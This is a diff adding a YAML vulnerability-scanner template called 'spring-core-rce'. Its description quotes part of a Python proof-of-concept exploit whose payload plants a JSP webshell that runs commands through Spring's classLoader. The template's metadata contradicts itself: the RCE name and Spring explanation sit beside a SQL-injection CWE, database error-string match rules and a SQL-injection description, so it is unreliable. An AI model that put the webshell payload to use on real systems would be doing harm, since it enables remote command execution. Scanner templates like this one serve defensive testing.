@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-5157'
+Name: 'spring-core-rce'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/challenges?id=1923'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】spring-core-rce
+  
+  【复现要点（语料节选）】
+  %3Ch1%3Espring-core-rce%3C/h1%3E
+  %3Ch3%3E漏洞原理%3C/h3%3E
+  %3Cp%3E从各大厂公开的漏洞通告中可以看到漏洞成因是因为当使用路由功能时，Spring Cloud Function将请求头中的“spring.cloud.function.routing-expression”参数作为 SpEL表达式进行处理，造成SpEL表达式注入漏洞，成功利用此漏洞可实现任意代码执行。%3C/p%3E
+  %3Cp%3E在线环境%3Cbr%3E
+  %3Ca href="https://ce.pwnthebox.com/challenges?id=1923"%3Ehttps://ce.pwnthebox.com/challenges?id=1923%3C/a%3E%3Cbr%3E
+  %3Ca href="mailto:2103950795@qq.com"%3E2103950795@qq.com%3C/a%3E/123456789%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240616/1718529070326887.png" alt="image"%3E%3Cbr%3E
+  直接使用poc进行攻击%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#coding:utf-8
+  import requests
+  import argparse
+  from urllib.parse import urljoin
+  def Exploit(url):
+   headers = {"suffix":"%>//",
+   "c1":"Runtime",
+   "c2":"<%",
+   "DNT":"1",
+   "Content-Type":"application/x-www-form-urlencoded"
+   }
+   data = "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20ou
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-7380）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107380
+  https://www.yuque.com/attachments/yuque/0/2024/txt/12574675/1714455774159-769e1f2d-7891-4934-b76c-8f151a84db72.txt?_lake_card=%7B%22src%22%3A%22https%3A%2F%2Fwww.yuque.com%2Fattachments%2Fyuque%2F0%2F2024%2Ftxt%2F12574675%2F1714455774159-769e1f2d-7891-4934-b76c-8f151a84db72.txt%22%2C%22name%22%3A%22spring-core-rce.py%22%2C%22size%22%3A1844%2C%22ext%22%3A%22txt%22%2C%22source%22%3A%22%22%2C%22status%22%3A%22done%22%2C%22download%22%3Afalse%2C%22taskId%22%3A%22u39fe2ea3-625c-4c59-ab96-da64b9859bb%22%2C%22taskType%22%3A%22transfer%22%2C%22type%22%3A%22text%2Fplain%22%2C%22mode%22%3A%22title%22%2C%22id%22%3A%22uf900dc98%22%2C%22card%22%3A%22file%22%7D
+  https://www.yuque.com/lemonlove7/wiki/ph886ra5oe2exubx
+  https://www.yuque.com/lemonlove7/wiki/ph886ra5oe2exubx%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: spring-core-rce
+    Description: |
+      【语料描述】spring-core-rce
+      
+      【复现要点（语料节选）】
+      %3Ch1%3Espring-core-rce%3C/h1%3E
+      %3Ch3%3E漏洞原理%3C/h3%3E
+      %3Cp%3E从各大厂公开的漏洞通告中可以看到漏洞成因是因为当使用路由功能时，Spring Cloud Function将请求头中的“spring.cloud.function.routing-expression”参数作为 SpEL表达式进行处理，造成SpEL表达式注入漏洞，成功利用此漏洞可实现任意代码执行。%3C/p%3E
+      %3Cp%3E在线环境%3Cbr%3E
+      %3Ca href="https://ce.pwnthebox.com/challenges?id=1923"%3Ehttps://ce.pwnthebox.com/challenges?id=1923%3C/a%3E%3Cbr%3E
+      %3Ca href="mailto:2103950795@qq.com"%3E2103950795@qq.com%3C/a%3E/123456789%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240616/1718529070326887.png" alt="image"%3E%3Cbr%3E
+      直接使用poc进行攻击%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#coding:utf-8
+      import requests
+      import argparse
+      from urllib.parse import urljoin
+      def Exploit(url):
+       headers = {"suffix":"%>//",
+       "c1":"Runtime",
+       "c2":"<%",
+       "DNT":"1",
+       "Content-Type":"application/x-www-form-urlencoded"
+       }
+       data = "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))!%3D-1)%7B%20ou
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-7380）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-7380)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-7380). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
